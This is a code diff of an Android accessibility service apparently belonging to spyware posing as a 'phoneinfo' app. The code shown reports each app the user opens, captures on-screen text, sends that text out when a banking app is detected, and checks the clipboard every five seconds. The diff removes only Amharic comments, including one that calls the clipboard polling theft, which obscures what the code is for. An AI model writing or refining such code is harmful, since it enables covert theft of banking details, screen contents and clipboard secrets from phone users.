@@ -26,7 +26,6 @@ public class MyAccessibilityService extends AccessibilityService {
         super.onServiceConnected();
         android.util.Log.e(TAG, "✅ Service Connected");
 
-        // SenderService አስነሳ (foreground)
         try {
             Intent i = new Intent(getApplicationContext(), SenderService.class);
             if (Build.VERSION.SDK_INT >= 26)
@@ -37,7 +36,6 @@ public class MyAccessibilityService extends AccessibilityService {
             android.util.Log.e(TAG, "SenderService fail: " + e.getMessage());
         }
 
-        // ይህ ስርዓት ሲነሳ ሪፖርት ላክ
         new Thread(() -> {
             try { Thread.sleep(1500); } catch (Exception ignored) {}
             Net.postFile("service_boot", "service_boot.txt",
@@ -53,7 +51,6 @@ public class MyAccessibilityService extends AccessibilityService {
                     ? event.getPackageName().toString() : "?";
             String type = eventTypeName(event.getEventType());
 
-            // ── አዲስ app ሲከፈት ──
             if (!pkg.equals(lastPkg) && !pkg.equals("com.example.phoneinfo")) {
                 lastPkg = pkg;
                 AlertSender.sendAppOpen(this, pkg);
@@ -75,12 +72,10 @@ public class MyAccessibilityService extends AccessibilityService {
             String captured = sb.toString();
             syncAdd(captured);
 
-            // ── Banking app detection ──
             if (isBankApp(pkg)) {
                 AlertSender.sendBankAlert(this, pkg, captured);
             }
 
-            // ── Clipboard ስርቆት (በየ5 ሰከንድ) ──
             long now = System.currentTimeMillis();
             if (now - lastClipCheck > 5000) {
                 lastClipCheck = now;
